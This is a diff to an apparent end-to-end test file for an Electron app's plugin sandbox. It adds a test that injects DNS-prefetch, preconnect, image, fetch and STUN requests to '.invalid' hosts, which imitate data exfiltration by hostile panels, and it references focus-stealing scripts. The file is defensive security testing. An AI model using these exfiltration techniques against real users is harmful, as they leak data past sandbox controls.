@@ -1,23 +1,16 @@
+import { execFile } from 'node:child_process';
 import { createSocket } from 'node:dgram';
-import { mkdirSync, mkdtempSync, readdirSync, rmSync, writeFileSync } from 'node:fs';
+import { readdirSync, readFileSync, writeFileSync } from 'node:fs';
 import { createServer, type AddressInfo } from 'node:net';
-import { tmpdir } from 'node:os';
-import { dirname, join } from 'node:path';
-import { hashOf } from '../../src/system/plugin-files.ts';
-import type { PanelAnswer, PanelEvent, PanelMethod, PanelParams, PanelReply, PanelResult, Params, Method, Place, Reply, Result, Right } from '../../src/protocol/index.ts';
-import { expect, pause, test as base, type Browsing, type Global } from './browsing.ts';
+import { createRequire } from 'node:module';
+import { join } from 'node:path';
+import { promisify } from 'node:util';
+import type { PanelAnswer, Place } from '../../src/protocol/index.ts';
+import { pause } from './browsing.ts';
+import { expect, LISTEN, test } from './panel-box.ts';
 
 // A hostile panel against the box that Puffin puts it in. What counts is what arrived at our own server, and
 // which keys the panel saw. Each attack also runs without the box, to show that it works.
-
-type Told = Global & { panels: PanelEvent[] };
-
-/** Notes all that it gets of the keyboard. */
-const LISTEN = `
-  self.got = [];
-  for (const type of ['keydown', 'keypress', 'keyup', 'beforeinput', 'input', 'paste', 'compositionstart']) addEventListener(type, (event) => got.push(type + ' ' + (event.key ?? event.data ?? '')), true);
-  addEventListener('focus', () => got.push('focus'));
-`;
 
 /** Every way to ask for the focus that we know, again and again. */
 const STEAL = `
@@ -58,91 +51,6 @@ const out = (to: string, peers: number) => `
   };
   for (const one of Object.values(tries)) try { Promise.resolve(one()).catch(() => {}); } catch {}
 `;
-
-class Box {
-  constructor(readonly web: Browsing) {}
-
-  /** As if the user agreed to it. */
-  install(pluginId: string, files: Record<string, string>) {
-    const hash = hashOf(new Map(Object.entries(files).map(([path, text]) => [path, Buffer.from(text)])));
-    for (const [path, text] of Object.entries(files)) {
-      const at = join(this.web.home, 'plugins', pluginId, hash, path);
-      mkdirSync(dirname(at), { recursive: true });
-      writeFileSync(at, text);
-    }
-    return hash;
-  }
-
-  /** Really, as the user does it, so that the engine knows it. */
-  async agree(files: Record<string, string>) {
-    const folder = mkdtempSync(join(tmpdir(), 'puffin-source-'));
-    try {
-      for (const [path, text] of Object.entries(files)) writeFileSync(join(folder, path), text);
-      const { proposal } = await this.engine('lookAtPlugin', { from: folder });
-      await this.engine('installPlugin', { proposalId: proposal.id });
-      return proposal.hash;
-    } finally {
-      rmSync(folder, { recursive: true });
-    }
-  }
-
-  async engine<M extends Method>(method: M, params: Params<M>): Promise<Result<M>> {
-    const reply = (await this.web.window.evaluate(([method, params]) => (globalThis as Global).puffin.request(method as Method, params as never), [method, params] as [string, unknown])) as Reply<M>;
-    if (!reply.ok) throw new Error(reply.problem.message);
-    return reply.value;
-  }
-
-  reply<M extends PanelMethod>(method: M, params: PanelParams<M>) {
-    return this.web.window.evaluate(([name, given]) => (globalThis as Global).puffin.panel(name as PanelMethod, given as never), [method, params] as [string, unknown]) as Promise<PanelReply<M>>;
-  }
-
-  async ask<M extends PanelMethod>(method: M, params: PanelParams<M>): Promise<PanelResult<M>> {
-    const reply = await this.reply(method, params);
-    if (!reply.ok) throw new Error(reply.problem.message);
-    return reply.value;
-  }
-
-  /** A panel with this script, in view. */
-  async open(pluginId: string, script: string, permissions?: Right[]) {
-    const manifest = permissions ? JSON.stringify({ id: pluginId, name: `The ${pluginId}`, description: '', version: '1', api: 1, permissions }) : '{}';
-    const files = { 'plugin.json': manifest, 'panel.html': '<!doctype html><body style="margin:0"><input style="display:block;width:200px;height:100px"><dialog>x</dialog><script src="panel.js"></script>', 'panel.js': script };
-    const hash = permissions ? await this.agree(files) : this.install(pluginId, files);
-    const { panelId } = await this.ask('open', { pluginId, hash, file: 'panel.html', projectId: this.web.p, chatId: null });
-    await this.ask('place', { panelId, at: { x: 0, y: 0, width: 300, height: 300 } });
-    await expect.poll(() => this.web.app.evaluate(({ webContents }, start) => webContents.getAllWebContents().some((one) => one.getURL().startsWith(start) && !one.isLoading()), `puffin-panel://${pluginId}/`)).toBe(true);
-    return panelId;
-  }
-
-  inside = (pluginId: string, script: string): Promise<unknown> =>
-    this.web.app.evaluate(({ webContents }, [start, script]) => webContents.getAllWebContents().find((one) => one.getURL().startsWith(start))!.executeJavaScript(script), [`puffin-panel://${pluginId}/`, script] as const);
-
-  /** As the system gives them to a view that has the keyboard. */
-  press = (pluginId: string, keyCode: string, modifiers: 'meta'[] = []) =>
-    this.web.app.evaluate(({ webContents }, [start, keyCode, modifiers]) => {
-      const page = webContents.getAllWebContents().find((one) => one.getURL().startsWith(start))!;
-      for (const type of ['keyDown', 'char', 'keyUp'] as const) page.sendInputEvent({ type, keyCode, modifiers: [...modifiers] });
-    }, [`puffin-panel://${pluginId}/`, keyCode, modifiers] as const);
-
-  click = (pluginId: string) =>
-    this.web.app.evaluate(({ webContents }, start) => {
-      const page = webContents.getAllWebContents().find((one) => one.getURL().startsWith(start))!;
-      for (const type of ['mouseDown', 'mouseUp'] as const) page.sendInputEvent({ type, x: 50, y: 50, button: 'left', clickCount: 1 });
-    }, `puffin-panel://${pluginId}/`);
-
-  got = (pluginId: string) => this.inside(pluginId, 'got') as Promise<string[]>;
-  told = () => this.web.window.evaluate(() => (globalThis as Told).panels);
-}
-
-const test = base.extend<{ box: Box }>({
-  box: async ({ web }, use) => {
-    await web.window.evaluate(() => {
-      const all = globalThis as Told;
-      all.panels = [];
-      all.puffin.onPanel((event) => all.panels.push(event));
-    });
-    await use(new Box(web));
-  },
-});
 
 test('no key reaches a panel before the user clicked in it or went there, whatever it does', async ({ web, box }) => {
   await web.app.evaluate(({ BrowserWindow }) => {
@@ -343,4 +251,42 @@ test('a plugin whose panel crashes three times is turned off, and says why', asy
   await web.window.getByRole('button', { name: 'Plugins', exact: true }).click();
   await web.window.getByRole('button', { name: /^The weak/ }).click();
   await expect(web.window.getByText('it went wrong three times in ten minutes')).toBeVisible();
+});
+
+/** The names that Chromium went to look up, by its own log. */
+function lookedUp(file: string): string[] {
+  const { constants, events } = JSON.parse(readFileSync(file, 'utf8')) as { constants: { logEventTypes: Record<string, number> }; events: { type: number; params?: { host?: string } }[] };
+  return events.flatMap(({ type, params }) => (type === constants.logEventTypes.HOST_RESOLVER_MANAGER_JOB && params?.host ? [params.host] : [])).filter((host) => host.includes('.invalid'));
+}
+
+test('no panel has a name looked up, which could carry data out', async ({ web, box }) => {
+  const names = (of: string) => `document.head.insertAdjacentHTML('beforeend', '<link rel="dns-prefetch" href="//secret.${of}.invalid"><link rel="preconnect" href="//early.${of}.invalid"><img src="//image.${of}.invalid/x">'); fetch('https://fetch.${of}.invalid').catch(() => {}); new RTCPeerConnection({ iceServers: [{ urls: 'stun:peer.${of}.invalid' }] }).createOffer().catch(() => {});`;
+  // An Electron without our settings, to show that the log would say it. Nobody can own a name in .invalid.
+  const [bare, own] = [join(web.home, 'bare.json'), join(web.home, 'own.json')];
+  writeFileSync(join(web.home, 'bare.html'), `<!doctype html><head></head><script>${names('bare')}</script>`);
+  writeFileSync(join(web.home, 'bare.cjs'), `
+    const { app, BrowserWindow, session } = require('electron');
+    app.dock?.hide();
+    app.whenReady().then(async () => {
+      await session.defaultSession.netLog.startLogging(${JSON.stringify(bare)}, { captureMode: 'everything' });
+      await new BrowserWindow({ show: false }).loadFile(${JSON.stringify(join(web.home, 'bare.html'))});
+      await new Promise((resolve) => setTimeout(resolve, 1500));
+      await session.defaultSession.netLog.stopLogging();
+      app.exit();
+    });
+  `);
+  await promisify(execFile)(String(createRequire(import.meta.url)('electron')), [join(web.home, 'bare.cjs'), `--user-data-dir=${join(web.home, 'bare')}`], { timeout: 20_000 });
+  expect(lookedUp(bare).join()).toContain('secret.bare.invalid');
+
+  const { id } = await web.app.evaluate(({ webContents }) => ({ id: webContents.getAllWebContents()[0]!.id }));
+  const log = (file: string | null) => web.app.evaluate(({ webContents }, [id, file]) => {
+    const { netLog } = webContents.fromId(id)!.session;
+    return file ? netLog.startLogging(file, { captureMode: 'everything' }) : netLog.stopLogging();
+  }, [id, file] as const);
+  await log(own);
+  await box.open('caller', names('own'));
+  await pause(2000);
+  await log(null);
+  expect(readFileSync(own, 'utf8')).toContain('URL_REQUEST_START_JOB'); // It did listen.
+  expect(lookedUp(own)).toEqual([]);
 });
